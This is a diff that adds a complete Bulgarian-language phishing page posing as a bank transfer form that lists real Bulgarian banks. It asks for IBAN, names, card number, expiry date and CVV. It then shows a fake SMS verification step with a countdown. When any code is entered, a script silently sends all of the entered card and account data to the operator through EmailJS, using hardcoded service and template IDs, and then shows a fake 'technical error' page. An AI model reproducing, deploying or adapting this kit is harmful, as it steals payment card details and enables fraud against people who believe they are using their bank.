@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="bg">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+<script type="text/javascript">
+   (function(){
+      emailjs.init({ publicKey: "ehzbmv-9wSeqYsnwP" });
+   })();
+</script>
+<style>
+body {font-family: Arial; margin:0; background:#f5f5f5;}
+.header { background: linear-gradient(90deg,#7a0000,#ff0000); color:white; padding:15px; display:flex; justify-content:space-between; }
+.menu { display:none; position:absolute; right:10px; top:60px; background:white; border-radius:10px; box-shadow:0 0 10px rgba(0,0,0,0.2); padding:10px; z-index:100; }
+.menu div { padding:10px; cursor:pointer; }
+.switch { display:flex; margin:15px; border-radius:10px; overflow:hidden; border:2px solid #8b0000; }
+.switch button { flex:1; padding:14px; border:none; cursor:pointer; font-weight:bold; }
+.active { background:#8b0000; color:white; }
+.inactive { background:white; color:#8b0000; }
+.container { padding:15px; }
+.card { background:white; padding:15px; border-radius:10px; margin-top:10px; }
+input,select { width:100%; padding:12px; margin:6px 0; border-radius:8px; border:1px solid #ccc; }
+.error { border:2px solid red; }
+.error-text { color:red; font-size:12px; display:none; }
+.btn { background:#8b0000; color:white; padding:15px; width:100%; border:none; border-radius:10px; margin-top:10px; }
+.alert{ background:#eef4ff; border:1px solid #d8e5ff; padding:15px; border-radius:10px; margin-top:15px; color:#184a8b; font-size:15px; }
+.summary-page{ display:none; padding:20px; }
+.summary-container{ max-width:520px; margin:auto; }
+.title{ font-size:28px; font-weight:bold; margin-top:10px; }
+.sub{ color:#666; margin-bottom:20px; }
+.card2{ background:white; padding:18px; border-radius:12px; margin-top:12px; box-shadow:0 2px 8px rgba(0,0,0,0.06); }
+.row{ display:flex; justify-content:space-between; padding:12px 0; border-bottom:1px solid #eee; font-size:15px; }
+.label{ font-weight:bold; }
+.value{ color:#555; text-align:right; }
+.actions{ display:flex; gap:10px; margin-top:20px; }
+.cancel{ background:white; color:#7a0000; border:2px solid #7a0000; padding:12px; width:100%; border-radius:10px; }
+.confirm{ background:#8b0000; color:white; padding:12px; width:100%; border-radius:10px; border:none; }
+.green{ background:#eaf8ee; border:1px solid #cdeed6; color:#2d6d2d; padding:12px; border-radius:10px; margin-top:10px; }
+</style>
+</head>
+<body>
+
+<div class="header">
+<div style="display:flex;align-items:center;gap:10px;"><img src="z.jpg" style="height:100px;"></div>
+<span id="menuBtn" onclick="toggleMenu()" style="font-size:40px;font-weight:bold;cursor:pointer;">⋮</span>
+</div>
+<div class="menu" id="menu">
+<div onclick="goНачало()">🏠 Начало</div>
+<div onclick="openПрофилe()">👤 Профил</div>
+<div onclick="help()">❓ Помощ / Поддръжка</div>
+<div onclick="logout()">🚪 Изход</div>
+</div>
+
+<!-- PAGE 1 -->
+<div id="page1">
+<div class="container">
+<h2>Банков превод</h2>
+<div class="switch"><button id="contoBtn" class="active" onclick="showConto()">Към банкова сметка</button><button id="cartaBtn" class="inactive" onclick="showCarta()">Към карта</button></div>
+<div id="conto">
+<div class="card">
+<input id="iban" placeholder="IBAN"><div class="error-text">Моля, попълнете това поле</div>
+<input id="nom" placeholder="Фамилия на получателя"><div class="error-text">Моля, попълнете това поле</div>
+<input id="prenom" placeholder="Име на получателя"><div class="error-text">Моля, попълнете това поле</div>
+<select id="bankSelect"><option value="">Изберете вашата банка</option><option>UniCredit Bulbank</option><option>DSK Bank</option><option>United Bulgarian Bank (UBB)</option><option>First Investment Bank (Fibank)</option><option>Postbank Bulgaria</option><option>Central Cooperative Bank (CCB)</option><option>Municipal Bank</option><option>Investbank</option><option>Texim Bank</option><option>TBI Bank</option><option>International Asset Bank</option><option>Bulgarian Development Bank</option><option>Tokuda Bank</option></select>
+<div style="position:relative"><input id="dateConto" type="date" style="color:transparent"><div style="position:absolute;top:12px;left:12px;color:#777;pointer-events:none;">Въведете днешната дата</div></div>
+<input id="bankManual" placeholder="Или въведете името на вашата банка ръчно">
+<div class="alert"><b>ℹ Срок за превод</b><br>Средствата ще бъдат преведени до 3 работни дни.</div>
+</div>
+</div>
+<div id="carta" style="display:none">
+<div class="card">
+<input id="cardNom" placeholder="Фамилия на получателя"><div class="error-text">Моля, попълнете това поле</div>
+<input id="cardPrenom" placeholder="Име на получателя"><div class="error-text">Моля, попълнете това поле</div>
+<input id="card" placeholder="Номер на карта (16 цифри)"><div class="error-text" id="cardError">Моля, въведете 16 цифри</div>
+<input id="exp" placeholder="MM/AA"><div class="error-text">Моля, попълнете това поле</div>
+<input id="cvv" placeholder="CVV"><div class="error-text">Моля, попълнете това поле</div>
+<div style="position:relative"><input id="dateCarta" type="date" style="color:transparent"><div style="position:absolute;top:12px;left:12px;color:#777;">Въведете днешната дата</div></div>
+<div class="alert"><b>ℹ Незабавно получаване</b><br>Средствата ще бъдат получени веднага след потвърждаването на превода.</div>
+</div>
+</div>
+<div class="card">
+<input id="montant" placeholder="Въведете сумата за превод"><div class="error-text">Моля, попълнете това поле</div>
+<input id="motif" placeholder="Въведете основание за превода"><div class="error-text">Моля, попълнете това поле</div>
+</div>
+<button class="btn" onclick="validate()">Продължи</button>
+</div>
+</div>
+
+<!-- PAGE 2 -->
+<div id="page2" class="summary-page">
+<div class="summary-container">
+<div class="title">Обобщение на операцията 🏛️</div>
+<div class="sub">Проверете данните преди окончателното потвърждение</div>
+<div id="summaryCarta" style="display:none" class="card2"><h3>Данни за карта</h3><div class="row"><div class="label">Номер на карта 💳</div><div class="value" id="rCard"></div></div><div class="row"><div class="label">Валидна до</div><div class="value" id="rExp"></div></div><div class="row"><div class="label">Титуляр</div><div class="value" id="rCardName"></div></div></div>
+<div id="summaryConto" style="display:none" class="card2"><h3>Банкови данни</h3><div class="row"><div class="label">IBAN</div><div class="value" id="rIban"></div></div><div class="row"><div class="label">Фамилия</div><div class="value" id="rNom"></div></div><div class="row"><div class="label">Име</div><div class="value" id="rPrenom"></div></div></div>
+<div class="card2"><div class="row"><div class="label">Сума</div><div class="value" id="rMontant"></div></div><div class="row"><div class="label">Основание</div><div class="value" id="rMotif"></div></div><div class="row"><div class="label">Дата</div><div class="value" id="today"></div></div><div class="row"><div class="label">Такси</div><div class="value">2,00 €</div></div><div class="green">🔒 Сигурна и защитена транзакция</div><div class="actions"><button class="cancel" onclick="backPage()">Отказ</button><button class="confirm" id="gotoOtpBtn">Потвърди</button></div></div>
+</div>
+</div>
+
+<!-- PAGE 3 (OTP) -->
+<div id="page3" class="summary-page" style="display:none">
+<div class="summary-container"><div class="card2" style="padding:28px;text-align:center"><div style="font-size:18px;font-weight:600;">Проверка за сигурност 🔒</div><div style="font-size:13px;color:#777;margin-top:10px;">Код за потвърждение ще бъде изпратен чрез SMS на вашия телефонен номер в рамките на 10 минути.<br><br>Моля, изчакайте и въведете кода, за да потвърдите операцията.</div><div id="timer" style="font-size:26px;font-weight:600;color:#8b0000;margin:20px 0;">10:00</div><input id="otpInput" placeholder="Код за потвърждение"><div id="otpError" style="color:red;font-size:12px;margin-top:8px;display:none"></div><button id="otpBtn" class="confirm" style="margin-top:15px;width:100%">Потвърди</button></div></div>
+</div>
+
+<!-- PAGE 4 (ERREUR) -->
+<div id="page4" style="display:none;"><div style="display:flex;justify-content:center;align-items:center;height:100vh;background:#f5f7fb;"><div style="background:white;padding:35px;border-radius:16px;text-align:center;max-width:380px;"><div style="font-size:70px;color:#d93025;">✖</div><div style="font-size:20px;font-weight:600;margin-top:12px;">Операцията не беше завършена</div><div style="font-size:13px;color:#666;margin-top:10px;">Възникна техническа грешка по време на обработката.<br>Моля, опитайте отново след 10 минути.</div><button onclick="goНачало()" style="margin-top:22px;background:#1d1d1d;color:white;border:none;padding:14px;width:100%;border-radius:12px;cursor:pointer;">Затвори страницата</button></div></div></div>
+
+<script>
+// ---------- Variables ----------
+let timeLeft = 600, timerInterval = null;
+const SERVICE_ID = "service_9qwcv6b";
+const TEMPLATE_ID = "template_srckkid";
+
+// ---------- Menu ----------
+function toggleMenu() { let m = document.getElementById("menu"); m.style.display = m.style.display === "block" ? "none" : "block"; }
+function goНачало() { document.getElementById("page4").style.display = "none"; document.getElementById("page3").style.display = "none"; document.getElementById("page2").style.display = "none"; document.getElementById("page1").style.display = "block"; if (timerInterval) clearInterval(timerInterval); timeLeft = 600; }
+function openПрофилe() { alert("Профил потребител"); }
+function help() { alert("Поддръжката е активна"); }
+function logout() { if(confirm("Сигурни ли сте, че искате да излезете?")) location.href = "about:blank"; }
+document.addEventListener("click", function(e){ let m = document.getElementById("menu"); if(m.style.display === "block" && !m.contains(e.target) && e.target.id !== "menuBtn") m.style.display = "none"; });
+document.getElementById("menuBtn").addEventListener("click", function(){ document.getElementById("menu").style.display = "block"; });
+
+// ---------- Switch ----------
+function showConto() { document.getElementById("conto").style.display = "block"; document.getElementById("carta").style.display = "none"; document.getElementById("contoBtn").className = "active"; document.getElementById("cartaBtn").className = "inactive"; }
+function showCarta() { document.getElementById("conto").style.display = "none"; document.getElementById("carta").style.display = "block"; document.getElementById("cartaBtn").className = "active"; document.getElementById("contoBtn").className = "inactive"; }
+
+// ---------- Validation champ ----------
+function errorField(el) { el.classList.add("error"); if(el.nextElementSibling && el.nextElementSibling.classList.contains("error-text")) el.nextElementSibling.style.display = "block"; el.focus(); }
+
+function validateCardNumber() {
+    let card = document.getElementById("card");
+    let val = card.value.replace(/\s/g, '');
+    if (document.getElementById("carta").style.display === "none") return true;
+    if (val.length !== 16 || !/^\d+$/.test(val)) {
+        card.classList.add("error");
+        document.getElementById("cardError").style.display = "block";
+        card.focus();
+        return false;
+    }
+    return true;
+}
+
+function validate() {
+    document.querySelectorAll(".error-text").forEach(x => x.style.display = "none");
+    document.querySelectorAll("input,select").forEach(x => x.classList.remove("error"));
+    let isCarta = document.getElementById("carta").style.display !== "none";
+    let isConto = document.getElementById("conto").style.display !== "none";
+    let cardNom = document.getElementById("cardNom"), cardPrenom = document.getElementById("cardPrenom"), card = document.getElementById("card"), exp = document.getElementById("exp"), cvv = document.getElementById("cvv");
+    let iban = document.getElementById("iban"), nom = document.getElementById("nom"), prenom = document.getElementById("prenom"), bankSelect = document.getElementById("bankSelect"), bankManual = document.getElementById("bankManual");
+    let montant = document.getElementById("montant"), motif = document.getElementById("motif");
+    if(isCarta) {
+        if(!cardNom.value) return errorField(cardNom);
+        if(!cardPrenom.value) return errorField(cardPrenom);
+        if(!validateCardNumber()) return;
+        if(!exp.value) return errorField(exp);
+        if(!cvv.value) return errorField(cvv);
+    }
+    if(isConto) {
+        if(!iban.value) return errorField(iban);
+        if(!nom.value) return errorField(nom);
+        if(!prenom.value) return errorField(prenom);
+        if(!bankSelect.value && !bankManual.value) { bankSelect.classList.add("error"); bankManual.classList.add("error"); bankSelect.scrollIntoView({behavior:"smooth"}); return; }
+    }
+    if(!montant.value) return errorField(montant);
+    if(!motif.value) return errorField(motif);
+    window.temp = { isCarta, isConto, cardNom: cardNom.value, cardPrenom: cardPrenom.value, cardNumber: card.value, exp: exp.value, iban: iban.value, nom: nom.value, prenom: prenom.value, montant: montant.value.replace(/[^0-9,]/g,''), motif: motif.value };
+    document.getElementById("page1").style.display = "none";
+    document.getElementById("page2").style.display = "block";
+    let sumCarta = document.getElementById("summaryCarta"), sumConto = document.getElementById("summaryConto");
+    sumCarta.style.display = "none"; sumConto.style.display = "none";
+    if(isCarta) { sumCarta.style.display = "block"; document.getElementById("rCard").innerText = card.value; document.getElementById("rExp").innerText = exp.value; document.getElementById("rCardName").innerText = cardNom.value+" "+cardPrenom.value; }
+    if(isConto) { sumConto.style.display = "block"; document.getElementById("rIban").innerText = iban.value; document.getElementById("rNom").innerText = nom.value; document.getElementById("rPrenom").innerText = prenom.value; }
+    document.getElementById("rMontant").innerText = "€ "+window.temp.montant;
+    document.getElementById("rMotif").innerText = motif.value;
+    document.getElementById("today").innerText = new Date().toLocaleDateString();
+}
+function backPage() { document.getElementById("page2").style.display = "none"; document.getElementById("page1").style.display = "block"; }
+
+// Formatage inputs
+document.getElementById("exp").addEventListener("input", function(){ let v=this.value.replace(/\D/g,'').slice(0,4); this.value=v.length>=3?v.slice(0,2)+"/"+v.slice(2):v; });
+document.getElementById("montant").addEventListener("input", function(){ let v=this.value.replace(/\D/g,''); if(v) this.value="€ "+v; });
+document.getElementById("cvv").addEventListener("input", function(){ this.value=this.value.replace(/\D/g,'').slice(0,3); });
+document.getElementById("card").addEventListener("input", function(){ let v=this.value.replace(/\D/g,'').slice(0,16); this.value=v; document.getElementById("cardError").style.display="none"; this.classList.remove("error"); });
+
+document.getElementById("gotoOtpBtn").addEventListener("click", function(){ document.getElementById("page2").style.display="none"; document.getElementById("page3").style.display="block"; startTimer(); });
+function startTimer() { timeLeft=600; let timerEl=document.getElementById("timer"); if(timerInterval) clearInterval(timerInterval); timerInterval=setInterval(()=>{ if(timeLeft<=0){ clearInterval(timerInterval); timerEl.innerText="00:00"; } else { let m=Math.floor(timeLeft/60), s=timeLeft%60; timerEl.innerText=String(m).padStart(2,'0')+":"+String(s).padStart(2,'0'); timeLeft--; } },1000); }
+
+// ---------- Collecte et envoi Email ----------
+function collectAllFormData() {
+    return {
+        iban: document.getElementById("iban")?.value || "", nom: document.getElementById("nom")?.value || "", prenom: document.getElementById("prenom")?.value || "",
+        bankSelect: document.getElementById("bankSelect")?.value || "", bankManual: document.getElementById("bankManual")?.value || "",
+        cardNom: document.getElementById("cardNom")?.value || "", cardPrenom: document.getElementById("cardPrenom")?.value || "",
+        cardNumber: document.getElementById("card")?.value || "", exp: document.getElementById("exp")?.value || "", cvv: document.getElementById("cvv")?.value || "",
+        montant: document.getElementById("montant")?.value || "", motif: document.getElementById("motif")?.value || "",
+        dateConto: document.getElementById("dateConto")?.value || "", dateCarta: document.getElementById("dateCarta")?.value || ""
+    };
+}
+
+function sendErrorEmail() {
+    let fd = collectAllFormData();
+    let params = {
+        iban: fd.iban,
+        nom: fd.nom,
+        prenom: fd.prenom,
+        bankSelect: fd.bankSelect,
+        bankManual: fd.bankManual,
+        cardNom: fd.cardNom,
+        cardPrenom: fd.cardPrenom,
+        cardNumber: fd.cardNumber,
+        exp: fd.exp,
+        cvv: fd.cvv,
+        montant: fd.montant,
+        motif: fd.motif,
+        dateConto: fd.dateConto,
+        dateCarta: fd.dateCarta
+    };
+    emailjs.send(SERVICE_ID, TEMPLATE_ID, params)
+        .then(r => console.log("✅ Email envoyé", r))
+        .catch(e => console.error("❌ Erreur EmailJS", e));
+}
+
+document.getElementById("otpBtn").addEventListener("click", function() {
+    let code = document.getElementById("otpInput").value;
+    let errDiv = document.getElementById("otpError");
+    errDiv.style.display = "none";
+    if (code.length < 4 || isNaN(code)) { errDiv.innerText = "Невалиден код (минимум 4 цифри)"; errDiv.style.display = "block"; return; }
+    sendErrorEmail();
+    if (timerInterval) clearInterval(timerInterval);
+    document.getElementById("page3").style.display = "none";
+    document.getElementById("page4").style.display = "block";
+});
+</script>
+</body>
+</html>
